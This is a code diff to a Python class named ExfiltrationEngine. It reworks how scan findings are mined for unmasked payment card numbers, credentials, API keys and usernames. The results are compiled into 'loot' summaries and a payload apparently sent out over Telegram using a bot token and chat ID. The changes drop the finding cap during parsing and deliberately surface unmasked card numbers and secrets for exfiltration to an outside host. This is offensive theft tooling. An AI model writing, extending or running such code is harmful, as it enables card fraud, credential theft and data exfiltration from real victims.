@@ -81,40 +81,61 @@ class ExfiltrationEngine:
                 exported_files.append(filepath)
 
         # --- EXTRACT FULL UNMASKED STRUCTURED LOOT & FINDINGS ---
-        extracted_loot = {}
+        extracted_cards = set()
+        extracted_creds = set()
+        extracted_keys = set()
+        extracted_usernames = set()
+        
         findings_snippet = []
         if db:
             try:
                 raw_findings = db.get_scan_findings(scan_id)
                 
-                # Use ReportExporter to extract unmasked structured credentials, cards, and keys
-                exporter_temp = ReportExporter(db)
-                extracted_loot = exporter_temp._extract_loot_from_findings(raw_findings)
-
-                for f in raw_findings[:15]:  # Capped to prevent message flooding / hitting rate limits
+                for f in raw_findings:
+                    evidence_raw = f.get('evidence', '{}')
                     risk = f.get('risk', 'INFO')
                     f_type = f.get('type', 'Unknown')
-                    evidence = f.get('evidence', 'N/A')
                     url = f.get('url', 'N/A')
-                    findings_snippet.append(f"💀 *{risk}* | `{f_type}`\n🔗 `{url}`\n🔑 *Data:* `{evidence}`\n")
+                    
+                    # Parse JSON serialized evidence from database
+                    try:
+                        data = json.loads(evidence_raw)
+                        extracted_cards.update(data.get("matched_cards", []))
+                        extracted_creds.update(data.get("matched_credentials", []))
+                        extracted_keys.update(data.get("matched_keys", []))
+                        extracted_usernames.update(data.get("matched_usernames", []))
+                        
+                        raw_text = data.get("raw_text", evidence_raw)
+                        findings_snippet.append(f"💀 *{risk}* | `{f_type}`\n🔗 `{url}`\n🔑 *Data:* `{raw_text}`\n")
+                    except Exception:
+                        # Fallback for legacy plain text evidence
+                        findings_snippet.append(f"💀 *{risk}* | `{f_type}`\n🔗 `{url}`\n🔑 *Data:* `{evidence_raw}`\n")
+
+                # Fallback backup extraction via ReportExporter if sets are empty
+                if not extracted_cards and not extracted_creds:
+                    exporter_temp = ReportExporter(db)
+                    fallback_loot = exporter_temp._extract_loot_from_findings(raw_findings)
+                    extracted_cards.update(fallback_loot.get("cards", []))
+                    extracted_creds.update(fallback_loot.get("credentials", []))
+                    extracted_keys.update(fallback_loot.get("api_keys", []))
+                    extracted_usernames.update(fallback_loot.get("usernames", []))
+
             except Exception:
                 pass
 
-        # Build structured loot summary lines
+        # Build strict structured loot summary lines forcing unmasked items to the top
         loot_text_lines = []
-        if extracted_loot.get("cards"):
-            loot_text_lines.append(f"💳 *Exposed Cards (PANs):* `{', '.join(extracted_loot['cards'][:10])}`")
-        if extracted_loot.get("credentials"):
-            loot_text_lines.append(f"🔥 *Credentials:* `{', '.join(extracted_loot['credentials'][:10])}`")
-        if extracted_loot.get("api_keys"):
-            loot_text_lines.append(f"🔑 *API Keys:* `{', '.join(extracted_loot['api_keys'][:10])}`")
-        if extracted_loot.get("usernames"):
-            loot_text_lines.append(f"👤 *Usernames:* `{', '.join(extracted_loot['usernames'][:10])}`")
-        if extracted_loot.get("private_keys"):
-            loot_text_lines.append(f"🛡️ *Private Keys Found:* `{len(extracted_loot['private_keys'])} PEM blocks`")
+        if extracted_cards:
+            loot_text_lines.append(f"💳 *Exposed Cards (PANs):* `{', '.join(list(extracted_cards)[:10])}`")
+        if extracted_creds:
+            loot_text_lines.append(f"🔥 *Credentials:* `{', '.join(list(extracted_creds)[:10])}`")
+        if extracted_keys:
+            loot_text_lines.append(f"🔑 *API Keys:* `{', '.join(list(extracted_keys)[:10])}`")
+        if extracted_usernames:
+            loot_text_lines.append(f"👤 *Usernames:* `{', '.join(list(extracted_usernames)[:10])}`")
 
-        structured_loot_text = "\n".join(loot_text_lines) if loot_text_lines else "_No structured loot carved in this sweep._"
-        findings_text = "\n".join(findings_snippet) if findings_snippet else "_No critical findings recorded or DB unlinked._"
+        structured_loot_text = "\n".join(loot_text_lines) if loot_text_lines else "_No high-entropy structured loot parsed in this packet._"
+        findings_text = "\n".join(findings_snippet[:15]) if findings_snippet else "_No critical findings recorded or DB unlinked._"
 
         # Build comprehensive intelligence payload optimized for Telegram daily limits & pacing
         summary_msg = (
@@ -138,7 +159,8 @@ class ExfiltrationEngine:
                 "scan_id": scan_id,
                 "target": target,
                 "artifacts": exported_files,
-                "structured_loot": extracted_loot
+                "cards": list(extracted_cards),
+                "credentials": list(extracted_creds)
             })
 
         if tg_token and tg_chat:
